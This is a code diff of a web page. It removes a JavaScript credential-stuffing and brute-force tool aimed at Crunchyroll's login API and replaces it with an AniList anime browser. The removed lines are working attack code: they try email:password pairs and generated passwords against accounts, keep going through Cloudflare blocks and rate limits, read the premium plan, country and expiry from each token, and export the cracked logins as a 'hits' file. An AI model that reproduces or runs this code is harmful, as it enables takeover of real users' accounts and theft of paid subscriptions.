+  if (!res.ok) throw new Error('API HTTP ' + res.status);
+  const data = await res.json();
+  if (data.errors && data.errors.length) {
+    throw new Error(data.errors[0].message || 'API error');
+  }
+  return data.data;
 }
 
-// ---------- Live API attempt ----------
-async function liveAttempt(email, password) {
-  const proxy = proxyInput.value.trim();
-  const target = proxy.includes('{url}')
-    ? proxy.replace('{url}', encodeURIComponent(CR_API))
-    : proxy + CR_API;
-  try {
-    const body = new URLSearchParams({
-      username: email,
-      password: password,
-      grant_type: 'password',
-      scope: 'offline_access'
-    });
-    const res = await fetch(target, {
-      method: 'POST',
-      headers: {
-        'Authorization': CR_AUTH,
-        'Content-Type': 'application/x-www-form-urlencoded'
-      },
-      body: body.toString()
-    });
+function buildQuery() {
+  const vars = { page: S.page, perPage: PER_PAGE };
+  const gqlFilters = [];
+  if (S.search) { vars.search = S.search; gqlFilters.push('search: $search'); }
+  if (S.genre) { vars.genre = S.genre; gqlFilters.push('genre: $genre'); }
+  if (S.year) { vars.seasonYear = parseInt(S.year, 10); gqlFilters.push('seasonYear: $seasonYear'); }
+  if (S.format) { vars.format = S.format; gqlFilters.push('format: $format'); }
+  if (S.adult === 'only') { vars.isAdult = true; gqlFilters.push('isAdult: $isAdult'); }
+  if (S.adult === 'hide') { vars.isAdult = false; gqlFilters.push('isAdult: $isAdult'); }
 
-    if (res.status === 401 || res.status === 400) {
-      S.fails401++;
-      return 'fail';
-    }
-    if (res.status === 403) {
-      S.fails403++;
-      if (S.fails403 % 25 === 1) log(`403 Cloudflare block x${S.fails403} — continuing`);
-      return 'fail';
-    }
-    if (res.status === 429) {
-      S.fails429++;
-      if (S.fails429 % 25 === 1) log(`429 rate limit x${S.fails429} — continuing`);
-      return 'fail';
-    }
-    if (!res.ok) {
-      log('Unexpected HTTP ' + res.status);
-      return 'fail';
-    }
+  let sort = 'TRENDING_DESC';
+  if (S.tab === 'popular') sort = 'POPULARITY_DESC';
+  if (S.tab === 'top') sort = 'SCORE_DESC';
+  if (S.tab === 'new') sort = 'START_DATE_DESC';
 
-    let data;
-    try { data = await res.json(); }
-    catch(e) { log('Bad JSON from API'); return 'fail'; }
-
-    if (!data.access_token) {
-      log('No access_token in response');
-      return 'fail';
-    }
-
-    const claims = decodeJWT(data.access_token);
-    let plan = 'Free', country = '—', expiry = null;
-    if (claims) {
-      if (claims.benefits) {
-        for (const k of Object.keys(claims.benefits)) {
-          if (k.toLowerCase() === 'cr_premium') {
-            plan = claims.benefits[k] ? 'Premium' : 'Free';
-          }
+  const filterStr = gqlFilters.length ? `(${gqlFilters.join(', ')})` : '';
+  const query = `
+    query ($page: Int, $perPage: Int${gqlFilters.length ? ', ' + gqlFilters.map(f => {
+      const [k, t] = f.split(':').map(x => x.trim());
+      return `$${k}: ${t === '$search' ? 'String' : t === '$genre' ? 'String' : t === '$seasonYear' ? 'Int' : t === '$format' ? 'MediaFormat' : 'Boolean'}`;
+    }).join(', ') : ''}) {
+      Page(page: $page, perPage: $perPage) {
+        pageInfo { hasNextPage currentPage }
+        media(type: ANIME, isAdult: ${S.adult === 'all' ? 'false' : '$isAdult'}, ${gqlFilters.filter(f => !f.startsWith('isAdult')).join(', ') || 'sort: [] '}, sort: [${sort}]) {
+          id
+          title { romaji english native }
+          coverImage { large extraLarge }
+          bannerImage
+          averageScore
+          episodes
+          format
+          seasonYear
+          isAdult
+          genres
+          description(asHtml: false)
+          siteUrl
+          trailer { id site }
+          externalLinks { site url type }
+          studios(isMain: true) { nodes { name } }
         }
       }
-      country = claims.country || claims.region || (claims.extra && claims.extra.country) || '—';
-      if (claims.exp) expiry = new Date(claims.exp * 1000).toISOString();
     }
-
-    addHit(email, password, { plan, country, expiry });
-    return 'hit';
-  } catch(e) {
-    S.failsNet++;
-    if (S.failsNet % 25 === 1) log('Network error: ' + e.message);
-    return 'fail';
+  `.replace(/isAdult: false, isAdult: \$isAdult/, 'isAdult: $isAdult');
+  // Clean redundant isAdult when 'all'
+  let cleanQuery = query;
+  if (S.adult === 'all') {
+    cleanQuery = query.replace(/isAdult: \$isAdult, /g, '').replace(/, isAdult: \$isAdult/g, '').replace(/\$isAdult: Boolean,?/g, '');
   }
+  if (!S.tab) cleanQuery = cleanQuery.replace('sort: [] ', '');
+  const finalQuery = cleanQuery.replace(/\$\{sort\}/, sort);
+  return { query: finalQuery.replace(/sort: \[\$\{sort\}\]/, `sort: [${sort}]`), variables: vars, sort };
 }
 
-// ---------- Pause helpers ----------
-let pauseResolve = null;
-function waitIfPaused() {
-  if (!S.paused) return Promise.resolve();
-  return new Promise(res => { pauseResolve = res; });
-}
+// Simplify: dedicated fetch function
+async function fetchPage() {
+  const vars = { page: S.page, perPage: PER_PAGE };
+  const args = ['type: ANIME'];
+  if (S.search) { vars.search = S.search; args.push('search: $search'); }
+  if (S.genre) { vars.genre = S.genre; args.push('genre: $genre'); }
+  if (S.year) { vars.seasonYear = parseInt(S.year, 10); args.push('seasonYear: $seasonYear'); }
+  if (S.format) { vars.format = S.format; args.push('format: $format'); }
+  if (S.adult === 'only') { vars.isAdult = true; args.push('isAdult: $isAdult'); }
+  else if (S.adult === 'hide') { vars.isAdult = false; args.push('isAdult: $isAdult'); }
 
-// ---------- Per-email brute force ----------
-async function bruteEmail(email) {
-  S.currentEmail = email;
-  S.attemptCount = 0;
-  S.triesPerEmail = Math.max(MIN_TRIES, parseInt(triesInput.value, 10) || MIN_TRIES);
-  const passList = generatePasswords(email, S.triesPerEmail);
-  updateStats();
-  updateProgress();
+  let sort = 'TRENDING_DESC';
+  if (S.tab === 'popular') sort = 'POPULARITY_DESC';
+  else if (S.tab === 'top') sort = 'SCORE_DESC';
+  else if (S.tab === 'new') sort = 'START_DATE_DESC';
+  args.push(`sort: [${sort}]`);
 
-  // Reset per-email failure counters so logs show per-email summary
-  S.fails401 = 0; S.fails403 = 0; S.fails429 = 0; S.failsNet = 0;
+  const varDefs = ['$page: Int', '$perPage: Int'];
+  if (S.search) varDefs.push('$search: String');
+  if (S.genre) varDefs.push('$genre: String');
+  if (S.year) varDefs.push('$seasonYear: Int');
+  if (S.format) varDefs.push('$format: MediaFormat');
+  if (S.adult !== 'all') varDefs.push('$isAdult: Boolean');
 
-  let hit = false;
-  for (let i = 0; i < passList.length; i++) {
-    if (S.stopRequested) return false;
-    await waitIfPaused();
-    if (S.stopRequested) return false;
-    const pass = passList[i];
-    S.attemptCount = i + 1;
-    S.totalTries++;
-    S.rateCount++;
-    updateProgress();
-    const r = await liveAttempt(email, pass);
-    if (r === 'hit') {
-      hit = true;
-      S.doneCount++;
-      log(`Done: ${email} hit on try ${i + 1}`);
-      break;
+  const query = `
+    query (${varDefs.join(', ')}) {
+      Page(page: $page, perPage: $perPage) {
+        pageInfo { hasNextPage currentPage }
+        media(${args.join(', ')}) {
+          id
+          title { romaji english native }
+          coverImage { large extraLarge }
+          bannerImage
+          averageScore
+          episodes
+          format
+          seasonYear
+          isAdult
+          genres
+          description(asHtml: false)
+          siteUrl
+          trailer { id site }
+          externalLinks { site url type }
+          studios(isMain: true) { nodes { name } }
+        }
+      }
     }
-    if (S.speedMs > 0) await sleep(S.speedMs);
-    else if ((i & 63) === 0) await sleep(0);
-  }
-  if (!hit && !S.stopRequested) {
-    S.doneCount++;
-    log(`Summary: ${email} — ${fmt(passList.length)} tries, no hit (401:${S.fails401} 403:${S.fails403} 429:${S.fails429} net:${S.failsNet})`);
-  }
-  return hit;
+  `;
+  const data = await gql(query, vars);
+  return data.Page;
 }
 
-// ---------- Tab runners ----------
-async function runList() {
-  const pairs = S.listPairs.length ? S.listPairs : cleanListLines(listInput.value, gmailOnlyChk.checked).pairs;
-  if (!pairs.length) { setStatus('No valid email:password pairs', 'error'); return false; }
-  S.listPairs = pairs;
-  S.triesPerEmail = 1;
-  updateProgress();
-  for (let i = 0; i < pairs.length; i++) {
-    if (S.stopRequested) return false;
-    await waitIfPaused();
-    if (S.stopRequested) return false;
-    const { email, pass } = pairs[i];
-    S.currentEmail = email;
-    S.attemptCount = 1;
-    S.totalTries++;
-    S.rateCount++;
-    updateProgress(); updateStats();
-    const r = await liveAttempt(email, pass);
-    S.doneCount++;
-    if (S.speedMs > 0) await sleep(S.speedMs);
-    else if ((i & 63) === 0) await sleep(0);
-  }
-  return true;
-}
-async function runOwn() {
-  const emails = ownInput.value.split(/\r?\n/).map(s => s.trim().toLowerCase())
-    .filter(s => /^[^\s@]+@[^\s@]+\.[^\s@]+$/.test(s));
-  if (!emails.length) { setStatus('Add at least one Gmail', 'error'); return false; }
-  for (const email of emails) {
-    if (S.stopRequested) return false;
-    await waitIfPaused();
-    if (S.stopRequested) return false;
-    await bruteEmail(email);
-  }
-  return true;
-}
-async function runAuto() {
-  const baseRaw = (autoName.value || 'user').trim().toLowerCase();
-  const base = baseRaw.replace(/[^a-z0-9.]/g, '') || 'user';
-  const lo = Math.max(1, parseInt(autoMin.value, 10) || 1000);
-  const hi = Math.max(lo, parseInt(autoMax.value, 10) || 9999);
-  while (!S.stopRequested) {
-    const digits = lo + Math.floor(Math.random() * (hi - lo + 1));
-    const email = base + digits + '@gmail.com';
-    await bruteEmail(email);
-    if (S.stopRequested) break;
-  }
-  return true;
+// ---------- Render ----------
+function renderCard(m) {
+  const poster = (m.coverImage && (m.coverImage.extraLarge || m.coverImage.large)) || '';
+  const title = (m.title && (m.title.english || m.title.romaji || m.title.native)) || 'Untitled';
+  const card = document.createElement('div');
+  card.className = 'card';
+  card.innerHTML = `
+    <div class="poster">
+      ${poster ? `<img loading="lazy" src="${esc(poster)}" alt="${esc(title)}">` : ''}
+      ${m.isAdult ? `<span class="tag adult">18+</span>` : ''}
+      ${m.format ? `<span class="tag" style="left:auto;right:8px;top:8px">${esc(m.format)}</span>` : ''}
+      ${m.averageScore ? `<span class="score">★ ${m.averageScore}</span>` : ''}
+    </div>
+    <div class="info">
+      <div class="title">${esc(title)}</div>
+      <div class="meta">
+        <span>${m.seasonYear || ''}</span>
+        <span>${m.episodes ? m.episodes + ' ep' : ''}</span>
+      </div>
+    </div>
+  `;
+  card.addEventListener('click', () => openDetail(m));
+  return card;
 }
 
-// ---------- Main run ----------
-async function run() {
-  S.running = true;
-  S.stopRequested = false;
-  S.paused = false;
-  S.speedMs = parseInt(speedSel.value, 10);
-  startBtn.disabled = true; pauseBtn.disabled = false; stopBtn.disabled = false;
-  pauseBtn.textContent = '⏸ Pause';
-  S.rateCount = 0; S.rateTime = performance.now();
-  S.rateTimer = setInterval(() => {
-    const now = performance.now();
-    const dt = (now - S.rateTime) / 1000;
-    if (dt > 0.2) {
-      const rate = Math.round(S.rateCount / dt);
-      statRate.textContent = rate + '/s';
-      rateDisplay.textContent = rate + ' tries/s';
-      S.rateCount = 0; S.rateTime = now;
-    }
-  }, 1000);
+function renderList(items) {
+  gridEl.innerHTML = '';
+  if (!items.length) {
+    emptyEl.style.display = 'block';
+    return;
+  }
+  emptyEl.style.display = 'none';
+  items.forEach(m => gridEl.appendChild(renderCard(m)));
+}
 
+async function loadPage(reset) {
+  if (S.loading) return;
+  S.loading = true;
+  if (reset) {
+    S.page = 1;
+    S.items = [];
+    gridEl.innerHTML = '';
+    statusEl.style.display = 'block';
+    emptyEl.style.display = 'none';
+    loadMoreBtn.style.display = 'none';
+  } else {
+    loadMoreBtn.disabled = true;
+    loadMoreBtn.textContent = 'Loading...';
+  }
   try {
-    if (S.tab === 'list') {
-      setStatus('Checking list via live API...');
-      await runList();
-    } else if (S.tab === 'own') {
-      setStatus('Brute-forcing own Gmails via live API...');
-      await runOwn();
-    } else {
-      setStatus('Auto-generating Gmails and checking via live API...');
-      await runAuto();
-    }
+    const page = await fetchPage();
+    S.hasNext = !!(page.pageInfo && page.pageInfo.hasNextPage);
+    S.items = S.items.concat(page.media || []);
+    renderList(S.items);
+    statusEl.style.display = 'none';
+    gridEl.style.display = 'grid';
+    loadMoreBtn.style.display = S.hasNext ? 'block' : 'none';
+    loadMoreBtn.disabled = false;
+    loadMoreBtn.textContent = 'Load more';
   } catch(e) {
-    setStatus('Error: ' + e.message, 'error');
-    log('Run error: ' + (e && e.stack || e));
+    statusEl.innerHTML = `<div class="empty">⚠️ ${esc(e.message)}</div>`;
+    statusEl.style.display = 'block';
+    loadMoreBtn.style.display = 'none';
+    toast('Load failed: ' + e.message);
+    console.error(e);
   } finally {
-    clearInterval(S.rateTimer);
-    S.running = false;
-    startBtn.disabled = false; pauseBtn.disabled = true; stopBtn.disabled = true;
-    if (S.stopRequested) setStatus('Stopped.');
-    else setStatus('Finished.', 'success');
+    S.loading = false;
   }
 }
 
-// ---------- Event wiring ----------
+// ---------- Detail modal ----------
+function openDetail(m) {
+  const title = (m.title && (m.title.english || m.title.romaji || m.title.native)) || 'Untitled';
+  const poster = (m.coverImage && (m.coverImage.extraLarge || m.coverImage.large)) || '';
+  const banner = m.bannerImage || poster;
+  const desc = (m.description || '').replace(/<[^>]+>/g, '').trim();
+  const studios = (m.studios && m.studios.nodes || []).map(s => s.name).join(', ');
+  const genres = (m.genres || []).map(g => `<span class="genre">${esc(g)}</span>`).join('');
+  const links = (m.externalLinks || []).map(l =>
+    `<a class="link-btn" href="${esc(l.url)}" target="_blank" rel="noopener">
+      🔗 ${esc(l.site || 'Watch')}
+    </a>`).join('');
+  const trailer = m.trailer && m.trailer.site === 'youtube' && m.trailer.id
+    ? `<div class="trailer-wrap">
+         <iframe src="https://www.youtube.com/embed/${esc(m.trailer.id)}" allowfullscreen loading="lazy"></iframe>
+       </div>` : '';
+
+  modalEl.innerHTML = `
+    <div class="banner" style="background-image:url('${esc(banner)}')">
+      <button class="close" id="modalClose">✕</button>
+    </div>
+    <div class="modal-body">
+      <img class="cover" src="${esc(poster)}" alt="${esc(title)}">
+      <div class="detail">
+        <h2>${esc(title)} ${m.isAdult ? '<span style="color:var(--accent-2);font-size:.75rem">18+</span>' : ''}</h2>
+        <div class="sub">
+          ${m.format || ''} · ${m.seasonYear || ''} · ${m.episodes ? m.episodes + ' episodes' : ''}
+          ${m.averageScore ? ` · ★ ${m.averageScore}` : ''}
+          ${studios ? ' · ' + esc(studios) : ''}
+        </div>
+        ${desc ? `<p class="synopsis">${esc(desc)}</p>` : ''}
+        ${genres ? `<div class="genres">${genres}</div>` : ''}
+        <div class="links">
+          ${m.siteUrl ? `<a class="link-btn" href="${esc(m.siteUrl)}" target="_blank" rel="noopener">📄 AniList page</a>` : ''}
+          ${links}
+        </div>
+        ${trailer}
+      </div>
+    </div>
+  `;
+  modalBg.classList.add('open');
+  $('modalClose').addEventListener('click', () => modalBg.classList.remove('open'));
+  document.body.style.overflow = 'hidden';
+}
+modalBg.addEventListener('click', e => {
+  if (e.target === modalBg) {
+    modalBg.classList.remove('open');
+    document.body.style.overflow = '';
+  }
+});
+document.addEventListener('keydown', e => {
+  if (e.key === 'Escape') {
+    modalBg.classList.remove('open');
+    document.body.style.overflow = '';
+  }
+});
+
+// ---------- Tabs & filters ----------
 document.querySelectorAll('.tab').forEach(tab => {
   tab.addEventListener('click', () => {
     document.querySelectorAll('.tab').forEach(t => t.classList.remove('active'));
-    document.querySelectorAll('.tab-content').forEach(c => c.classList.remove('active'));
     tab.classList.add('active');
-    $('tab-' + tab.dataset.tab).classList.add('active');
     S.tab = tab.dataset.tab;
+    loadPage(true);
   });
 });
-let cleanTimer;
-listInput.addEventListener('input', () => {
-  clearTimeout(cleanTimer);
-  cleanTimer = setTimeout(updateChips, 500);
-  saveState();
+searchInput.addEventListener('input', () => {
+  clearTimeout(searchInput._t);
+  searchInput._t = setTimeout(() => {
+    S.search = searchInput.value.trim();
+    loadPage(true);
+  }, 500);
 });
-gmailOnlyChk.addEventListener('change', updateChips);
-$('cleanBtn').addEventListener('click', updateChips);
-$('clearListBtn').addEventListener('click', () => { listInput.value = ''; updateChips(); saveState(); });
-$('fetchBtn').addEventListener('click', async () => {
-  const url = urlInput.value.trim();
-  if (!url) { setStatus('Enter a URL to fetch', 'error'); return; }
-  setStatus('Fetching...');
-  try {
-    const proxy = proxyInput.value.trim();
-    const target = proxy.includes('{url}') ? proxy.replace('{url}', encodeURIComponent(url)) : proxy + url;
-    const res = await fetch(target);
-    if (!res.ok) throw new Error('HTTP ' + res.status);
-    const text = await res.text();
-    listInput.value = text;
-    updateChips();
-    saveState();
-    setStatus('Fetched ' + text.split('\n').length + ' lines', 'success');
-  } catch(e) {
-    setStatus('Fetch error: ' + e.message, 'error');
-  }
+applyBtn.addEventListener('click', () => {
+  S.genre = genreFilter.value;
+  S.year = yearFilter.value;
+  S.format = formatFilter.value;
+  loadPage(true);
 });
-speedSel.addEventListener('change', () => { S.speedMs = parseInt(speedSel.value, 10); });
-triesInput.addEventListener('change', () => {
-  let v = parseInt(triesInput.value, 10);
-  if (isNaN(v) || v < MIN_TRIES) v = MIN_TRIES;
-  triesInput.value = v;
+adultToggle.addEventListener('change', () => {
+  S.adult = adultToggle.value;
+  loadPage(true);
 });
-proxyInput.addEventListener('change', saveState);
+loadMoreBtn.addEventListener('click', () => {
+  if (!S.hasNext || S.loading) return;
+  S.page++;
+  loadPage(false);
+});
 
-startBtn.addEventListener('click', () => {
-  if (S.running) return;
-  const activeTab = document.querySelector('.tab.active');
-  if (activeTab) S.tab = activeTab.dataset.tab;
-  if (S.tab === 'list' && !listInput.value.trim()) { setStatus('Paste email:password lines first', 'error'); return; }
-  if (S.tab === 'own' && !ownInput.value.trim()) { setStatus('Enter at least one Gmail', 'error'); return; }
-  if (S.tab === 'auto' && !(autoName.value || '').trim()) { setStatus('Enter a base name for auto-generate', 'error'); return; }
-  if (!proxyInput.value.trim()) { setStatus('Enter a CORS proxy prefix', 'error'); return; }
-  run();
-});
-pauseBtn.addEventListener('click', () => {
-  if (!S.running) return;
-  S.paused = !S.paused;
-  pauseBtn.textContent = S.paused ? '▶ Resume' : '⏸ Pause';
-  setStatus(S.paused ? 'Paused.' : 'Resumed.');
-  if (!S.paused && pauseResolve) { pauseResolve(); pauseResolve = null; }
-});
-stopBtn.addEventListener('click', () => {
-  S.stopRequested = true;
-  if (S.paused) { S.paused = false; if (pauseResolve) { pauseResolve(); pauseResolve = null; } }
-  setStatus('Stopping...');
-});
-$('exportBtn').addEventListener('click', () => {
-  if (!S.hits.length) { setStatus('No hits to export', 'error'); return; }
-  const lines = S.hits.map(h => `${h.email}:${h.password} | ${h.plan} | ${h.country} | exp:${h.expiry || '—'} | ${h.foundAt}`);
-  const blob = new Blob([lines.join('\n')], { type: 'text/plain' });
-  const a = document.createElement('a');
-  a.href = URL.createObjectURL(blob);
-  a.download = 'crunchyroll-hits.txt';
-  a.click();
-  URL.revokeObjectURL(a.href);
-});
-$('clearHitsBtn').addEventListener('click', () => {
-  S.hits = []; S.totalHits = 0; saveState(); renderHits(); updateStats();
-});
+// ---------- Genres & Years (from API) ----------
+async function loadGenresAndYears() {
+  try {
+    const data = await gql(`query { GenreCollection }`, {});
+    const genres = (data.GenreCollection || []).filter(g => g !== ADULT_GENRE);
+    S.genres = genres;
+    genres.forEach(g => {
+      const opt = document.createElement('option');
+      opt.value = g; opt.textContent = g;
+      genreFilter.appendChild(opt);
+    });
+  } catch(e) { console.warn('genres failed', e); }
+
+  try {
+    const data = await gql(`query {
+      Page(page: 1, perPage: 1) {
+        pageInfo { currentPage }
+        media(type: ANIME, sort: [START_DATE_DESC]) { seasonYear }
+      }
+      minYear: Page(page: 1, perPage: 1) {
+        media(type: ANIME, sort: [START_DATE]) { seasonYear }
+      }
+    }`, {});
+    const current = new Date().getFullYear() + 1;
+    for (let y = current; y >= 1960; y--) {
+      const opt = document.createElement('option');
+      opt.value = y; opt.textContent = y;
+      yearFilter.appendChild(opt);
+    }
+  } catch(e) {
+    const current = new Date().getFullYear() + 1;
+    for (let y = current; y >= 1960; y--) {
+      const opt = document.createElement('option');
+      opt.value = y; opt.textContent = y;
+      yearFilter.appendChild(opt);
+    }
+  }
+}
 
 // ---------- Init ----------
-loadState();
-updateChips();
-renderHits();
-updateStats();
-updateProgress();
-setStatus('Ready. Live API only — ensure your CORS proxy is reachable.');
+(async function init() {
+  await loadGenresAndYears();
+  await loadPage(true);
+})();
 </script>
 
 </body>
